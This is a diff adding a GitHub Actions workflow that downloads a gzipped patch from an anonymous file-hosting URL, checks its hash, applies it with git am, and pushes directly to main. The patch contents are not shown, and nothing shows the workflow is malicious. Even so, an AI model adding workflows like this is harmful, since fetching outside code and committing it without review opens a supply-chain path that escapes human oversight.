@@ -1,0 +1,41 @@
+name: Temp push sync docs
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+concurrency:
+  group: tmp-sync-docs-push
+  cancel-in-progress: false
+
+jobs:
+  push:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: main
+          fetch-depth: 0
+      - name: Apply patch
+        run: |
+          set -euo pipefail
+          curl -fsSL "https://envs.sh/fhI7idev.gz" -o /tmp/sync_docs.patch.gz
+          echo "e63e23183423e5ede88a2467b0230fa652ed1e0a4a51194e6be90e48ac9380c0  /tmp/sync_docs.patch.gz" | sha256sum -c -
+          gzip -dc /tmp/sync_docs.patch.gz > /tmp/sync_docs.patch
+          git config user.name "Freebuff"
+          git config user.email "noreply@freebuff.com"
+          git am --3way /tmp/sync_docs.patch
+          git log --oneline -4
+      - name: Push main with retry
+        run: |
+          set -euo pipefail
+          for i in 1 2 3 4 5; do
+            if git push origin HEAD:main; then exit 0; fi
+            sleep $((i*12))
+            git fetch origin main
+            git rebase origin/main || { git rebase --abort || true; exit 1; }
+          done
+          exit 1
